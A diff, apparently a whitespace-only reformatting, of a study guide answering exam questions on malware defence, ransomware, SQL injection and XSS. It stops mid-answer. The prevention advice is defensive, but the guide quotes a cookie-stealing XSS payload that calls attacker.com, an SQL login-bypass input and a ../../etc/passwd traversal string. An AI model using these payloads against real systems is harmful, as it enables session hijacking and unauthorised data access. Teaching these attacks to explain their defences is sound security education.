-    - Guiding principle: defence in depth. No single control is sufficient, so layers are combined so that the failure of one does not expose the whole system.
+   - Guiding principle: defence in depth. No single control is sufficient, so layers are combined so that the failure of one does not expose the whole system.
 
 18. **What protection do you provide for your computer from malware?** *[Bangladesh Bank Assistant Programmer 2019 compact it 1155 (ET: DU)]*
 
 Answer: Malware protection works best as several layers, not one product.
 
-    (a) Software protection
-    - Install antivirus / anti-malware and keep its definitions updated automatically. Enable real-time scanning.
-    - Enable the firewall — the built-in Windows or Linux firewall catches outbound connections a Trojan makes to its controller.
-    - Keep everything patched — the operating system, browser, Java, PDF reader and Office. Most infections exploit a vulnerability for which a patch already existed.
-    - Use a modern browser with safe-browsing enabled and an ad/script blocker.
+   (a) Software protection
+   - Install antivirus / anti-malware and keep its definitions updated automatically. Enable real-time scanning.
+   - Enable the firewall — the built-in Windows or Linux firewall catches outbound connections a Trojan makes to its controller.
+   - Keep everything patched — the operating system, browser, Java, PDF reader and Office. Most infections exploit a vulnerability for which a patch already existed.
+   - Use a modern browser with safe-browsing enabled and an ad/script blocker.
 
-    (b) Safe usage habits
-    - Do not open unexpected email attachments or links, even from a known sender — their account may be compromised.
-    - Download software only from official sources. Never use cracked or pirated software; it is one of the most common malware carriers.
-    - Scan USB drives before opening them, and disable autorun.
-    - Verify before enabling macros in Office documents.
-    - Check the URL before entering credentials.
+   (b) Safe usage habits
+   - Do not open unexpected email attachments or links, even from a known sender — their account may be compromised.
+   - Download software only from official sources. Never use cracked or pirated software; it is one of the most common malware carriers.
+   - Scan USB drives before opening them, and disable autorun.
+   - Verify before enabling macros in Office documents.
+   - Check the URL before entering credentials.
 
-    (c) System configuration
-    - Run as a standard user, not administrator, for daily work. Malware then cannot install system-wide.
-    - Enable UAC so privilege elevation requires explicit approval.
-    - Disable unnecessary services and ports.
-    - Use strong unique passwords with a password manager, and enable multi-factor authentication.
-    - Encrypt the disk so data is protected if the machine is stolen.
+   (c) System configuration
+   - Run as a standard user, not administrator, for daily work. Malware then cannot install system-wide.
+   - Enable UAC so privilege elevation requires explicit approval.
+   - Disable unnecessary services and ports.
+   - Use strong unique passwords with a password manager, and enable multi-factor authentication.
+   - Encrypt the disk so data is protected if the machine is stolen.
 
-    (d) Backup and recovery
-    - Keep regular backups, with at least one copy offline or immutable. This is the only reliable defence against ransomware.
-    - Test restores periodically — an untested backup is only an assumption.
+   (d) Backup and recovery
+   - Keep regular backups, with at least one copy offline or immutable. This is the only reliable defence against ransomware.
+   - Test restores periodically — an untested backup is only an assumption.
 
-    (e) Monitoring
-    - Watch for symptoms: sudden slowness, unexpected pop-ups, unknown programs starting, high disk or network activity, and disabled antivirus.
+   (e) Monitoring
+   - Watch for symptoms: sudden slowness, unexpected pop-ups, unknown programs starting, high disk or network activity, and disabled antivirus.
 
-    - The most effective single measure remains prompt patching combined with not running unknown software — technology cannot fully compensate for a user who chooses to run a malicious file.
+   - The most effective single measure remains prompt patching combined with not running unknown software — technology cannot fully compensate for a user who chooses to run a malicious file.
 
 19. **Describe five types of malware threats and mention five known countermeasures.** *[Combined 3 Banks Assistant Programmer 2018 compact it 1197-1198 (ET: N/A)]*
 
 Answer:
 
-    (a) Five types of malware threat
+   (a) Five types of malware threat
 
-    1. Virus
-    - Attaches itself to a legitimate file and replicates when that file is executed. Corrupts or deletes data.
-    - Requires user action and a host file. Example: CIH, Melissa.
+   1. Virus
+   - Attaches itself to a legitimate file and replicates when that file is executed. Corrupts or deletes data.
+   - Requires user action and a host file. Example: CIH, Melissa.
 
-    2. Worm
-    - A standalone program that copies itself across networks automatically by exploiting vulnerabilities, with no user involvement.
-    - Consumes bandwidth heavily and spreads extremely fast. Example: Conficker, Blaster.
+   2. Worm
+   - A standalone program that copies itself across networks automatically by exploiting vulnerabilities, with no user involvement.
+   - Consumes bandwidth heavily and spreads extremely fast. Example: Conficker, Blaster.
 
-    3. Trojan horse
-    - Disguised as legitimate software so the user installs it voluntarily. Does not self-replicate.
-    - Opens backdoors, steals credentials, logs keystrokes. Example: Zeus, Emotet.
+   3. Trojan horse
+   - Disguised as legitimate software so the user installs it voluntarily. Does not self-replicate.
+   - Opens backdoors, steals credentials, logs keystrokes. Example: Zeus, Emotet.
 
-    4. Ransomware
-    - Encrypts the victim's data and demands payment for the key. Modern variants also steal the data first and threaten to publish it.
-    - Example: WannaCry, LockBit.
+   4. Ransomware
+   - Encrypts the victim's data and demands payment for the key. Modern variants also steal the data first and threaten to publish it.
+   - Example: WannaCry, LockBit.
 
-    5. Spyware / Keylogger
-    - Secretly monitors the user, recording keystrokes, screenshots, browsing history and credentials, and sends them to the attacker.
-    - Often bundled with free software. Example: various banking keyloggers, Pegasus.
+   5. Spyware / Keylogger
+   - Secretly monitors the user, recording keystrokes, screenshots, browsing history and credentials, and sends them to the attacker.
+   - Often bundled with free software. Example: various banking keyloggers, Pegasus.
 
-    (b) Five known countermeasures
+   (b) Five known countermeasures
 
-    1. Antivirus and EDR with real-time protection
-    - Signature, heuristic and behavioural detection on every endpoint, with automatic definition updates.
+   1. Antivirus and EDR with real-time protection
+   - Signature, heuristic and behavioural detection on every endpoint, with automatic definition updates.
 
-    2. Patch management
-    - Prompt application of OS and software security updates. Worms and most exploits depend on a known unpatched vulnerability.
+   2. Patch management
+   - Prompt application of OS and software security updates. Worms and most exploits depend on a known unpatched vulnerability.
 
-    3. Firewall and network segmentation
-    - Blocks unauthorised inbound access and outbound command-and-control traffic; segmentation limits how far malware can spread after a breach.
+   3. Firewall and network segmentation
+   - Blocks unauthorised inbound access and outbound command-and-control traffic; segmentation limits how far malware can spread after a breach.
 
-    4. Regular offline backups with tested restores
-    - The 3-2-1 rule: three copies, two media types, one off-site. This is the only reliable recovery from ransomware.
+   4. Regular offline backups with tested restores
+   - The 3-2-1 rule: three copies, two media types, one off-site. This is the only reliable recovery from ransomware.
 
-    5. User awareness training and least privilege
-    - Most malware arrives through a person opening something. Training plus running users as non-administrators prevents both the initial click and the system-wide installation that would follow.
+   5. User awareness training and least privilege
+   - Most malware arrives through a person opening something. Training plus running users as non-administrators prevents both the initial click and the system-wide installation that would follow.
 
-    - Additional controls: email and web filtering, application whitelisting, multi-factor authentication, disabling macros by default, and removable media control.
+   - Additional controls: email and web filtering, application whitelisting, multi-factor authentication, disabling macros by default, and removable media control.
 
    Five types, five answers
    ![The malware families — virus, worm, trojan, ransomware, spyware, rootkit, adware, botnet](images/malware-types-gfg.webp)
@@ -3682,50 +3682,50 @@ Answer:
 
 Answer: A ransomware attack is a cyber attack in which malware encrypts the victim's files or locks the entire system, making the data inaccessible, and the attacker then demands a ransom — usually in cryptocurrency — in exchange for the decryption key.
 
-    How the attack proceeds
-    - Infection — arrives through a phishing attachment, a malicious link, an unpatched vulnerability, or a compromised RDP session with a weak password.
-    - Establish and spread — gains persistence and moves laterally across the network to maximise damage.
-    - Exfiltrate — modern ransomware steals the data BEFORE encrypting it.
-    - Encrypt — files are encrypted with strong cryptography, and shadow copies and backups are deleted.
-    - Extort — a ransom note appears demanding payment, usually with a deadline.
+   How the attack proceeds
+   - Infection — arrives through a phishing attachment, a malicious link, an unpatched vulnerability, or a compromised RDP session with a weak password.
+   - Establish and spread — gains persistence and moves laterally across the network to maximise damage.
+   - Exfiltrate — modern ransomware steals the data BEFORE encrypting it.
+   - Encrypt — files are encrypted with strong cryptography, and shadow copies and backups are deleted.
+   - Extort — a ransom note appears demanding payment, usually with a deadline.
 
-    Types
-    - Crypto ransomware — encrypts files (the common form).
-    - Locker ransomware — locks the whole screen or device without encrypting files.
-    - Double extortion — encrypt AND threaten to publish the stolen data, so backups alone do not remove the leverage.
-    - RaaS (Ransomware as a Service) — kits sold to less skilled criminals, which is why attack volume has grown so fast.
+   Types
+   - Crypto ransomware — encrypts files (the common form).
+   - Locker ransomware — locks the whole screen or device without encrypting files.
+   - Double extortion — encrypt AND threaten to publish the stolen data, so backups alone do not remove the leverage.
+   - RaaS (Ransomware as a Service) — kits sold to less skilled criminals, which is why attack volume has grown so fast.
 
-    Impact
-    - Operational shutdown, financial loss, data breach, regulatory penalties and reputational damage.
+   Impact
+   - Operational shutdown, financial loss, data breach, regulatory penalties and reputational damage.
 
-    Prevention and response
-    - Prevention: offline and immutable backups with tested restores, prompt patching, email filtering, EDR, network segmentation, least privilege, MFA, and disabling unnecessary RDP.
-    - Response: isolate infected machines immediately, do not pay, identify the strain, restore from clean backups, patch the entry point, reset credentials and report to the authorities.
+   Prevention and response
+   - Prevention: offline and immutable backups with tested restores, prompt patching, email filtering, EDR, network segmentation, least privilege, MFA, and disabling unnecessary RDP.
+   - Response: isolate infected machines immediately, do not pay, identify the strain, restore from clean backups, patch the entry point, reset credentials and report to the authorities.
 
 21. **c) What is a computer virus? Name of the two software that are used to prevent the virus.** *[Ministry of Finance Programmer 2013 compact it 1272 (ET: N/A)]*
 
 Answer:
 
-    (a) Computer virus
-    - A malicious program that attaches itself to a legitimate file or program and replicates by copying itself into other files, damaging data or disrupting the system.
-    - It cannot execute on its own — the infected host file must be run first.
-    - VIRUS stands for Vital Information Resources Under Seize.
-    - Types: boot sector virus, file infector, macro virus, polymorphic virus, resident virus, multipartite virus.
-    - Symptoms: slow performance, frequent crashes, unexpected pop-ups, files changing size or disappearing, and unusually high disk activity.
+   (a) Computer virus
+   - A malicious program that attaches itself to a legitimate file or program and replicates by copying itself into other files, damaging data or disrupting the system.
+   - It cannot execute on its own — the infected host file must be run first.
+   - VIRUS stands for Vital Information Resources Under Seize.
+   - Types: boot sector virus, file infector, macro virus, polymorphic virus, resident virus, multipartite virus.
+   - Symptoms: slow performance, frequent crashes, unexpected pop-ups, files changing size or disappearing, and unusually high disk activity.
 
-    (b) Two software used to prevent viruses
-    - Kaspersky Anti-Virus
-    - Norton Antivirus (Symantec)
+   (b) Two software used to prevent viruses
+   - Kaspersky Anti-Virus
+   - Norton Antivirus (Symantec)
 
-    Other antivirus software
-    - Windows Defender (built into Windows), Avast, AVG, Bitdefender, McAfee, ESET NOD32, Malwarebytes, Trend Micro, Sophos.
+   Other antivirus software
+   - Windows Defender (built into Windows), Avast, AVG, Bitdefender, McAfee, ESET NOD32, Malwarebytes, Trend Micro, Sophos.
 
-    How antivirus prevents infection
-    - Real-time scanning of files as they are opened, downloaded or executed.
-    - Signature detection against a database of known malware, updated frequently.
-    - Heuristic and behavioural analysis to catch new and modified variants.
-    - Quarantine and removal of infected files.
-    - Web and email protection, blocking malicious sites and attachments before they reach the user.
+   How antivirus prevents infection
+   - Real-time scanning of files as they are opened, downloaded or executed.
+   - Signature detection against a database of known malware, updated frequently.
+   - Heuristic and behavioural analysis to catch new and modified variants.
+   - Quarantine and removal of infected files.
+   - Web and email protection, blocking malicious sites and attachments before they reach the user.
 
 ## Web Security Vulnerabilities (21)
 
@@ -4187,77 +4187,77 @@ Answer: SQL injection is an attack in which malicious SQL is inserted into an ap
 
 Answer: The standard reference is the OWASP Top 10. The main web application attacks:
 
-    Injection attacks
-    - SQL Injection — malicious SQL executed by the database.
-    - Command Injection — OS commands executed on the server.
-    - LDAP / XML / NoSQL injection — the same idea against other interpreters.
+   Injection attacks
+   - SQL Injection — malicious SQL executed by the database.
+   - Command Injection — OS commands executed on the server.
+   - LDAP / XML / NoSQL injection — the same idea against other interpreters.
 
-    Client-side attacks
-    - Cross-Site Scripting (XSS) — script runs in another user's browser. Stored, reflected and DOM-based.
-    - Cross-Site Request Forgery (CSRF) — victim's browser is made to send an unwanted authenticated request.
-    - Clickjacking — an invisible frame captures the victim's clicks.
+   Client-side attacks
+   - Cross-Site Scripting (XSS) — script runs in another user's browser. Stored, reflected and DOM-based.
+   - Cross-Site Request Forgery (CSRF) — victim's browser is made to send an unwanted authenticated request.
+   - Clickjacking — an invisible frame captures the victim's clicks.
 
-    Authentication and session attacks
-    - Broken authentication — weak password policy, no lockout, predictable session IDs.
-    - Session hijacking — stealing a session cookie to impersonate a user.
-    - Session fixation — forcing a known session ID on the victim.
-    - Credential stuffing and brute force.
+   Authentication and session attacks
+   - Broken authentication — weak password policy, no lockout, predictable session IDs.
+   - Session hijacking — stealing a session cookie to impersonate a user.
+   - Session fixation — forcing a known session ID on the victim.
+   - Credential stuffing and brute force.
 
-    Access control attacks
-    - Insecure Direct Object Reference (IDOR) — changing `id=101` to `id=102` to read another user's record.
-    - Privilege escalation — a normal user gaining administrative rights.
-    - Directory traversal — `../../etc/passwd` to read files outside the web root.
+   Access control attacks
+   - Insecure Direct Object Reference (IDOR) — changing `id=101` to `id=102` to read another user's record.
+   - Privilege escalation — a normal user gaining administrative rights.
+   - Directory traversal — `../../etc/passwd` to read files outside the web root.
 
-    Configuration and design flaws
-    - Security misconfiguration — default credentials, directory listing enabled, verbose errors.
-    - Sensitive data exposure — data sent or stored unencrypted.
-    - Vulnerable and outdated components — an unpatched library in the dependency tree.
-    - Server-Side Request Forgery (SSRF) — the server is made to fetch a URL of the attacker's choosing.
-    - File upload vulnerability — uploading a web shell.
+   Configuration and design flaws
+   - Security misconfiguration — default credentials, directory listing enabled, verbose errors.
+   - Sensitive data exposure — data sent or stored unencrypted.
+   - Vulnerable and outdated components — an unpatched library in the dependency tree.
+   - Server-Side Request Forgery (SSRF) — the server is made to fetch a URL of the attacker's choosing.
+   - File upload vulnerability — uploading a web shell.
 
-    Availability attacks
-    - DoS / DDoS against the application layer, and resource exhaustion through expensive queries.
+   Availability attacks
+   - DoS / DDoS against the application layer, and resource exhaustion through expensive queries.
 
-    - Common root cause across most of them: trusting input, or trusting the client. Every one of these is prevented by validating on the server and never assuming the request came from your own page.
+   - Common root cause across most of them: trusting input, or trusting the client. Every one of these is prevented by validating on the server and never assuming the request came from your own page.
 
 13. **Write down the counter measure of SQL injection attack.** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
 
 Answer: Countermeasures in order of effectiveness.
 
-    1. Parameterised queries / prepared statements — the primary countermeasure
-    ```java
-    PreparedStatement ps = conn.prepareStatement(
-        "SELECT * FROM accounts WHERE acc_no = ? AND pin = ?");
-    ps.setString(1, accNo);
-    ps.setString(2, pin);
-    ```
-    - The query structure is compiled before the data arrives, so input can never change its meaning. This eliminates the vulnerability rather than filtering it.
+   1. Parameterised queries / prepared statements — the primary countermeasure
+   ```java
+   PreparedStatement ps = conn.prepareStatement(
+       "SELECT * FROM accounts WHERE acc_no = ? AND pin = ?");
+   ps.setString(1, accNo);
+   ps.setString(2, pin);
+   ```
+   - The query structure is compiled before the data arrives, so input can never change its meaning. This eliminates the vulnerability rather than filtering it.
 
-    2. Stored procedures
-    - Predefined queries with parameters, provided the procedure itself does not build dynamic SQL internally.
+   2. Stored procedures
+   - Predefined queries with parameters, provided the procedure itself does not build dynamic SQL internally.
 
-    3. Input validation (whitelisting)
-    - Enforce expected data type, length, format and character set. Reject invalid input rather than trying to clean it.
+   3. Input validation (whitelisting)
+   - Enforce expected data type, length, format and character set. Reject invalid input rather than trying to clean it.
 
-    4. Principle of least privilege
-    - The application's database account should have only SELECT, INSERT and UPDATE on the tables it needs — never DROP, never DBA rights. This limits the damage even if injection succeeds.
+   4. Principle of least privilege
+   - The application's database account should have only SELECT, INSERT and UPDATE on the tables it needs — never DROP, never DBA rights. This limits the damage even if injection succeeds.
 
-    5. Escaping special characters
-    - Only where parameterisation is genuinely impossible, using the database driver's own escaping function.
+   5. Escaping special characters
+   - Only where parameterisation is genuinely impossible, using the database driver's own escaping function.
 
-    6. Error handling
-    - Show generic messages to users; log full details server-side. Detailed SQL errors are a roadmap for the attacker.
+   6. Error handling
+   - Show generic messages to users; log full details server-side. Detailed SQL errors are a roadmap for the attacker.
 
-    7. Web Application Firewall
-    - Blocks known injection patterns. A useful layer, but not a substitute for fixing the code.
+   7. Web Application Firewall
+   - Blocks known injection patterns. A useful layer, but not a substitute for fixing the code.
 
-    8. Use an ORM
-    - Hibernate, Entity Framework and Django ORM generate parameterised queries by default.
+   8. Use an ORM
+   - Hibernate, Entity Framework and Django ORM generate parameterised queries by default.
 
-    9. Regular testing
-    - Automated scanning (sqlmap, OWASP ZAP), manual penetration testing, and code review focused on how queries are constructed.
+   9. Regular testing
+   - Automated scanning (sqlmap, OWASP ZAP), manual penetration testing, and code review focused on how queries are constructed.
 
-    10. Keep the database and drivers patched, disable dangerous features such as `xp_cmdshell`, and monitor query logs for anomalies.
+   10. Keep the database and drivers patched, disable dangerous features such as `xp_cmdshell`, and monitor query logs for anomalies.
 
    The countermeasures
    ![SQL injection: untrusted input concatenated into a query lets the attacker read or change the database](images/sql-injection-gfg.webp)
@@ -4268,26 +4268,26 @@ Answer: Countermeasures in order of effectiveness.
 
 Answer: Two key differences:
 
-    1. Target and execution location
-    - SQL injection targets the SERVER's database. The malicious code executes on the server, inside the database engine.
-    - XSS targets ANOTHER USER's browser. The malicious code executes on the client side, in the victim's browser.
+   1. Target and execution location
+   - SQL injection targets the SERVER's database. The malicious code executes on the server, inside the database engine.
+   - XSS targets ANOTHER USER's browser. The malicious code executes on the client side, in the victim's browser.
 
-    2. Language injected and what is compromised
-    - SQL injection injects SQL, and compromises the DATA — the attacker can read, modify or delete the entire database.
-    - XSS injects JavaScript or HTML, and compromises the USER — the attacker steals session cookies, credentials and acts as that user.
+   2. Language injected and what is compromised
+   - SQL injection injects SQL, and compromises the DATA — the attacker can read, modify or delete the entire database.
+   - XSS injects JavaScript or HTML, and compromises the USER — the attacker steals session cookies, credentials and acts as that user.
 
-    Fuller comparison
+   Fuller comparison
 
-    | Point | SQL Injection | XSS |
-    |---|---|---|
-    | Injected language | SQL | JavaScript / HTML |
-    | Executes on | Server (database) | Client (victim's browser) |
-    | Victim | The application and its data | Another user of the application |
-    | Data at risk | Entire database | Session cookies, user data on the page |
-    | Main prevention | Parameterised queries | Output encoding and CSP |
-    | Severity | Usually critical — total data loss | High — account takeover |
+   | Point | SQL Injection | XSS |
+   |---|---|---|
+   | Injected language | SQL | JavaScript / HTML |
+   | Executes on | Server (database) | Client (victim's browser) |
+   | Victim | The application and its data | Another user of the application |
+   | Data at risk | Entire database | Session cookies, user data on the page |
+   | Main prevention | Parameterised queries | Output encoding and CSP |
+   | Severity | Usually critical — total data loss | High — account takeover |
 
-    - Shared root cause: both arise from untrusted input being interpreted as code rather than data. The fix in both cases is to keep data and code strictly separate — parameterisation for SQL, encoding for HTML.
+   - Shared root cause: both arise from untrusted input being interpreted as code rather than data. The fix in both cases is to keep data and code strictly separate — parameterisation for SQL, encoding for HTML.
 
    Two clear differences
    ![An SQL injection attack passing crafted SQL into the application's database query](images/sql-injection-gfg.webp)
@@ -4298,27 +4298,27 @@ Answer: Two key differences:
 
 Answer: SQL injection is a vulnerability where an attacker inserts malicious SQL through a user input field, causing the database to run unintended commands. It occurs whenever user input is concatenated directly into a SQL query.
 
-    Example
-    ```sql
-    -- Vulnerable login query
-    SELECT * FROM users WHERE username='$user' AND password='$pass'
+   Example
+   ```sql
+   -- Vulnerable login query
+   SELECT * FROM users WHERE username='$user' AND password='$pass'
 
-    -- Attacker enters username:  admin' --
-    SELECT * FROM users WHERE username='admin' --' AND password=''
-    ```
-    - The `--` comments out the password check, so the attacker logs in as admin without a password.
+   -- Attacker enters username:  admin' --
+   SELECT * FROM users WHERE username='admin' --' AND password=''
+   ```
+   - The `--` comments out the password check, so the attacker logs in as admin without a password.
 
-    Prevention
-    - Prepared statements with bound parameters — the definitive fix. Query structure is fixed before input arrives, so input can never alter it.
-    - Stored procedures using parameters.
-    - Whitelist input validation — accept only the expected type, length and characters.
-    - Least-privilege database account — no DROP, no administrative rights, and only the tables the application needs.
-    - Escape input only where parameterisation is impossible, using the driver's own escape function.
-    - Generic error messages so database internals are never disclosed.
-    - ORM frameworks that parameterise automatically.
-    - Web Application Firewall and regular penetration testing as additional layers.
+   Prevention
+   - Prepared statements with bound parameters — the definitive fix. Query structure is fixed before input arrives, so input can never alter it.
+   - Stored procedures using parameters.
+   - Whitelist input validation — accept only the expected type, length and characters.
+   - Least-privilege database account — no DROP, no administrative rights, and only the tables the application needs.
+   - Escape input only where parameterisation is impossible, using the driver's own escape function.
+   - Generic error messages so database internals are never disclosed.
+   - ORM frameworks that parameterise automatically.
+   - Web Application Firewall and regular penetration testing as additional layers.
 
-    - The order matters: parameterised queries first, everything else as defence in depth. Validation and WAF alone are not sufficient, because attackers routinely bypass filters.
+   - The order matters: parameterised queries first, everything else as defence in depth. Validation and WAF alone are not sufficient, because attackers routinely bypass filters.
 
    The mechanism and the cure
    ![An SQL injection attack through a vulnerable web form](images/sql-injection-gfg.webp)
@@ -4329,39 +4329,39 @@ Answer: SQL injection is a vulnerability where an attacker inserts malicious SQL
 
 Answer: XSS is a vulnerability that lets an attacker inject malicious script into a web page, which then executes in the browsers of other users who view that page, running with those users' privileges and session.
 
-    Types
-    - Stored (persistent) — the script is saved on the server, in a comment, profile or forum post, and served to every visitor. Most dangerous.
-    - Reflected (non-persistent) — the script is included in a crafted URL and echoed back in the response. The victim must click the link.
-    - DOM-based — client-side JavaScript inserts untrusted data into the DOM without sanitising it; the server never sees the payload.
+   Types
+   - Stored (persistent) — the script is saved on the server, in a comment, profile or forum post, and served to every visitor. Most dangerous.
+   - Reflected (non-persistent) — the script is included in a crafted URL and echoed back in the response. The victim must click the link.
+   - DOM-based — client-side JavaScript inserts untrusted data into the DOM without sanitising it; the server never sees the payload.
 
-    Example
-    ```html
-    <script>fetch('http://attacker.com/?c=' + document.cookie)</script>
-    ```
-    - Posted as a comment, this sends every reader's session cookie to the attacker.
+   Example
+   ```html
+   <script>fetch('http://attacker.com/?c=' + document.cookie)</script>
+   ```
+   - Posted as a comment, this sends every reader's session cookie to the attacker.
 
-    How to fix it
+   How to fix it
 
-    1. Output encoding — the primary fix
-    - Encode all untrusted data for the context in which it appears. In HTML, `<` becomes `&lt;` and `>` becomes `&gt;`, so the browser DISPLAYS the text instead of executing it.
-    - Different contexts need different encoding: HTML body, HTML attribute, JavaScript, CSS and URL each have their own rules.
+   1. Output encoding — the primary fix
+   - Encode all untrusted data for the context in which it appears. In HTML, `<` becomes `&lt;` and `>` becomes `&gt;`, so the browser DISPLAYS the text instead of executing it.
+   - Different contexts need different encoding: HTML body, HTML attribute, JavaScript, CSS and URL each have their own rules.
 
-    2. Input validation and sanitisation
-    - Whitelist what is allowed. For rich text, use a maintained sanitiser such as DOMPurify — never write your own filter.
+   2. Input validation and sanitisation
+   - Whitelist what is allowed. For rich text, use a maintained sanitiser such as DOMPurify — never write your own filter.
 
-    3. Content Security Policy (CSP)
-    - An HTTP header telling the browser to execute scripts only from approved sources, which blocks injected inline script even if it gets through.
+   3. Content Security Policy (CSP)
+   - An HTTP header telling the browser to execute scripts only from approved sources, which blocks injected inline script even if it gets through.
 
-    4. HttpOnly and Secure cookies
-    - `HttpOnly` prevents JavaScript from reading the session cookie, so even a successful XSS cannot steal the session.
+   4. HttpOnly and Secure cookies
+   - `HttpOnly` prevents JavaScript from reading the session cookie, so even a successful XSS cannot steal the session.
 
-    5. Safe DOM APIs
-    - Use `textContent` instead of `innerHTML`; avoid `eval()` and `document.write()`.
+   5. Safe DOM APIs
+   - Use `textContent` instead of `innerHTML`; avoid `eval()` and `document.write()`.
 
-    6. Use a framework with automatic escaping
-    - React, Angular and Vue escape output by default. Disabling that (`dangerouslySetInnerHTML`) is where XSS usually re-enters.
+   6. Use a framework with automatic escaping
+   - React, Angular and Vue escape output by default. Disabling that (`dangerouslySetInnerHTML`) is where XSS usually re-enters.
 
-    - Golden rule: never trust input, always encode output — and encode according to where the data will actually be placed.
+   - Golden rule: never trust input, always encode output — and encode according to where the data will actually be placed.
 
    How the script gets in
    ![A cross-site scripting attack: the injected script is stored on the server and executed in other users' browsers](images/xss-attack-gfg.webp)
@@ -4372,40 +4372,40 @@ Answer: XSS is a vulnerability that lets an attacker inject malicious script int
 
 Answer: SQL injection is a web application vulnerability in which an attacker submits crafted input containing SQL syntax, which the application concatenates into a query, causing the database to execute the attacker's commands.
 
-    What an attacker can achieve
-    - Bypass login without a password, read the entire database including password hashes, modify or delete records, escalate privileges, and in poorly configured systems execute operating system commands.
+   What an attacker can achieve
+   - Bypass login without a password, read the entire database including password hashes, modify or delete records, escalate privileges, and in poorly configured systems execute operating system commands.
 
-    How to protect a web application
+   How to protect a web application
 
-    (a) Code level — the real fix
-    - Use prepared statements with bound parameters everywhere. There should be no string concatenation of user input into SQL anywhere in the codebase.
-    - Use stored procedures with parameters.
-    - Use an ORM that parameterises by default.
-    - Apply whitelist input validation on type, length and format.
+   (a) Code level — the real fix
+   - Use prepared statements with bound parameters everywhere. There should be no string concatenation of user input into SQL anywhere in the codebase.
+   - Use stored procedures with parameters.
+   - Use an ORM that parameterises by default.
+   - Apply whitelist input validation on type, length and format.
 
-    (b) Database level
-    - Least privilege for the application account — no DDL rights, no administrative rights.
-    - Separate accounts for read and write operations.
-    - Disable dangerous stored procedures such as `xp_cmdshell`.
-    - Keep the database engine patched.
+   (b) Database level
+   - Least privilege for the application account — no DDL rights, no administrative rights.
+   - Separate accounts for read and write operations.
+   - Disable dangerous stored procedures such as `xp_cmdshell`.
+   - Keep the database engine patched.
 
-    (c) Application configuration
-    - Generic error pages — never expose SQL errors or stack traces.
-    - Disable verbose debugging in production.
-    - Encrypt sensitive columns so stolen data is less useful.
+   (c) Application configuration
+   - Generic error pages — never expose SQL errors or stack traces.
+   - Disable verbose debugging in production.
+   - Encrypt sensitive columns so stolen data is less useful.
 
-    (d) Perimeter and monitoring
-    - Web Application Firewall with injection rule sets.
-    - Database activity monitoring to alert on unusual query patterns.
-    - Centralised logging into a SIEM.
+   (d) Perimeter and monitoring
+   - Web Application Firewall with injection rule sets.
+   - Database activity monitoring to alert on unusual query patterns.
+   - Centralised logging into a SIEM.
 
-    (e) Process
-    - Secure coding standards and mandatory code review.
-    - SAST and DAST in the build pipeline.
-    - Regular independent VAPT.
-    - Developer training — this vulnerability persists because developers keep writing concatenated queries.
+   (e) Process
+   - Secure coding standards and mandatory code review.
+   - SAST and DAST in the build pipeline.
+   - Regular independent VAPT.
+   - Developer training — this vulnerability persists because developers keep writing concatenated queries.
 
-    - Summary: SQL injection is completely preventable at the code level. Every other control is damage limitation for the cases the code missed.
+   - Summary: SQL injection is completely preventable at the code level. Every other control is damage limitation for the cases the code missed.
 
    Protecting the application
    ![An SQL injection attack reaching the database through a web application's query](images/sql-injection-gfg.webp)
@@ -4416,26 +4416,26 @@ Answer: SQL injection is a web application vulnerability in which an attacker su
 
 Answer: SQL injection is a code injection attack in which malicious SQL statements are inserted into an application's input fields and then executed by the backend database, allowing unauthorised access to or manipulation of data.
 
-    Ways to prevent it — eight main methods
+   Ways to prevent it — eight main methods
 
-    1. Prepared statements (parameterised queries) — the most effective. The SQL structure is fixed before user data is bound, so input can never be interpreted as code.
+   1. Prepared statements (parameterised queries) — the most effective. The SQL structure is fixed before user data is bound, so input can never be interpreted as code.
 
-    2. Stored procedures — predefined queries taking parameters, provided no dynamic SQL is built inside them.
+   2. Stored procedures — predefined queries taking parameters, provided no dynamic SQL is built inside them.
 
-    3. Input validation (whitelisting) — accept only the expected data type, length, format and character set; reject everything else.
+   3. Input validation (whitelisting) — accept only the expected data type, length, format and character set; reject everything else.
 
-    4. Escaping user input — using the database driver's own escape function, for the rare case where parameterisation is impossible.
+   4. Escaping user input — using the database driver's own escape function, for the rare case where parameterisation is impossible.
 
-    5. Least privilege — the application's database account should hold only the minimum rights, never DROP or DBA privileges.
+   5. Least privilege — the application's database account should hold only the minimum rights, never DROP or DBA privileges.
 
-    6. Proper error handling — generic messages to the user, full details logged server-side only.
+   6. Proper error handling — generic messages to the user, full details logged server-side only.
 
-    7. ORM frameworks — Hibernate, Entity Framework, Django ORM and similar generate parameterised SQL automatically.
+   7. ORM frameworks — Hibernate, Entity Framework, Django ORM and similar generate parameterised SQL automatically.
 
-    8. Web Application Firewall and regular testing — a WAF blocks known injection patterns, and VAPT plus automated scanning finds what code review missed.
+   8. Web Application Firewall and regular testing — a WAF blocks known injection patterns, and VAPT plus automated scanning finds what code review missed.
 
-    - Additional supporting measures: keep the database patched, disable dangerous features such as `xp_cmdshell`, encrypt sensitive columns, and monitor database activity for anomalous queries.
-    - The essential point: methods 1 and 2 eliminate the vulnerability; the rest reduce the damage if it slips through.
+   - Additional supporting measures: keep the database patched, disable dangerous features such as `xp_cmdshell`, encrypt sensitive columns, and monitor database activity for anomalous queries.
+   - The essential point: methods 1 and 2 eliminate the vulnerability; the rest reduce the damage if it slips through.
 
    Ways to prevent it
    ![SQL injection through a vulnerable input field](images/sql-injection-gfg.webp)
@@ -4446,30 +4446,30 @@ Answer: SQL injection is a code injection attack in which malicious SQL statemen
 
 Answer:
 
-    (a) What XSS means
-    - Cross-Site Scripting is a web vulnerability in which an attacker injects malicious script (usually JavaScript) into a web page. When another user loads that page, the script executes in THEIR browser, with their session and their privileges.
-    - The application is the delivery vehicle; the victim is another user of the site.
+   (a) What XSS means
+   - Cross-Site Scripting is a web vulnerability in which an attacker injects malicious script (usually JavaScript) into a web page. When another user loads that page, the script executes in THEIR browser, with their session and their privileges.
+   - The application is the delivery vehicle; the victim is another user of the site.
 
-    Types
-    - Stored XSS — the payload is saved on the server and served to everyone who views the page.
-    - Reflected XSS — the payload is in a crafted URL and echoed back in the response.
-    - DOM-based XSS — client-side JavaScript writes untrusted data into the page.
+   Types
+   - Stored XSS — the payload is saved on the server and served to everyone who views the page.
+   - Reflected XSS — the payload is in a crafted URL and echoed back in the response.
+   - DOM-based XSS — client-side JavaScript writes untrusted data into the page.
 
-    What an attacker gains
-    - Session cookie theft leading to account takeover, keylogging, defacement, redirecting users to phishing sites, and performing actions as the victim.
+   What an attacker gains
